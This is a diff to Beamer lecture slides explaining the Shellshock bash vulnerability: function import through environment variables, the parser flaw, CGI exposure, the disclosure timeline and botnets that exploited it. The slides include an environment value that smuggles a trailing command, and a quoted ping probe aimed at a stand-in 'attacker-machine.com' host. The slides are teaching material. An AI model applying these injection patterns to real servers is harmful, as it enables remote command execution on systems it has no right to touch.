@@ -42,19 +42,19 @@
 \column{0.3\textwidth}
 Environment variable:
 \begin{minted}{bash}
-> export foo='Hello!'
+> export foo='Hello'
 > bash
 $ echo $foo
-Hello!
+Hello
 \end{minted}
 
 \pause
 \column{0.4\textwidth}
 Function definition:
 \begin{minted}{bash}
-$ foo () { echo Hello! }
+$ foo () { echo Hello; }
 $ foo
-Hello!
+Hello
 
 \end{minted}
 \end{columns}
@@ -67,10 +67,10 @@ Hello!
 Function definition in an environment \\
 variable imported by bash:
 \begin{minted}{bash}
-> export foo='() { echo Hello!; }'
+> export foo='() { echo Hello; }'
 > bash
 $ foo
-Hello!
+Hello
 \end{minted}
 \end{columns}
 \begin{center}
@@ -82,12 +82,12 @@ Hello!
 \frametitle{Faulty implementation}
 \begin{center}
 \begin{onlyenv}<1>
-\mintinline{bash}{foo='() { echo Hello!; }'}
+\mintinline{bash}{foo='() { echo Hello; }'}
 \end{onlyenv}
 \begin{onlyenv}<2- >
-\mintinline{bash}{foo='() { echo Hello!; }'}
+\mintinline{bash}{foo='() { echo Hello; }'}
 $\quad\to\quad$
-\mintinline{bash}{foo () { echo Hello!; }}
+\mintinline{bash}{foo () { echo Hello; }}
 \end{onlyenv}
 \end{center}
 
@@ -103,10 +103,10 @@ $\quad\to\quad$
 \catcode`\?=\active
 \def?#1?{\pause}
 \begin{minted}[escapeinside=||]{bash}
-> export foo='() { echo Hello!; }; echo Oh no!'
+> export foo='() { echo Hello; }; echo Oh no!'
 |? ?|> bash
-Oh no!
-$
+|? ?|Oh no!
+|? ?|$
 \end{minted}
 \endgroup
 \end{columns}
@@ -142,7 +142,7 @@ an attacker has remote command execution.
 \node[ellipse, draw] (server) {HTTP Server};
 \node[ellipse, draw] (script) [right=of server] {CGI Script};
 \draw[-latex, thick] (server) to[out=30, in=150] node[above] (req) {HTTP request} (script);
-\draw[-latex, thick] (script) to[out=210, in=330] node[below] {HTML reply} (server);
+\draw[-latex, thick] (script) to[out=210, in=330] node[below] {HTTP reply} (server);
 \node<2-> (bash) [above right=0.5 of script] {calls bash};
 \node<2-> (env) [above left=0.3of req] {uses env variables};
 \draw<2->[-{Straight Barb},draw=red, shorten >=5pt] (bash) -- (script);
@@ -150,7 +150,7 @@ an attacker has remote command execution.
 \end{tikzpicture}
 \end{center}
 
-CGI scripts are  used for dynamic websites. Generally, the data from an HTTP request is given to a script, and the script displays a response HTML to be sent back.
+CGI scripts are  used for dynamic websites. Generally, the data from an HTTP request is given to a script, and the script prints a response to be sent back.
 \end{frame}
 
 \begin{frame}[fragile]
@@ -210,7 +210,7 @@ ping -c 1 -p [random string] attacker-machine.com
 \pause
 \item 2014-09-24, 12pm: The vulnerability is announced.
 \pause
-\item 2014-09-24, 9pm: A new RCE is found in the parsing of imported functions and assigned CVE-7169.
+\item 2014-09-24, 9pm: A new RCE is found in the parsing of imported functions and assigned CVE-2014-7169.
 \pause
 \item 2014-09-25 Multiple complete patches are suggested.
 \pause
@@ -228,6 +228,7 @@ ping -c 1 -p [random string] attacker-machine.com
 
 \begin{frame}
 \frametitle{Attacks}
+\pause
 \begin{center}
 Scanning, Reverse shell, DDos
 \end{center}
@@ -238,6 +239,7 @@ Botnet ``Thanks-Rob'':
 \item Repurposing of a PoC by Robert Graham to install backdoor malware.
 \end{itemize}
 \pause
+\ \\
 Botnet ``wopbot'':
 \begin{itemize}
 \item DDos against Akamai
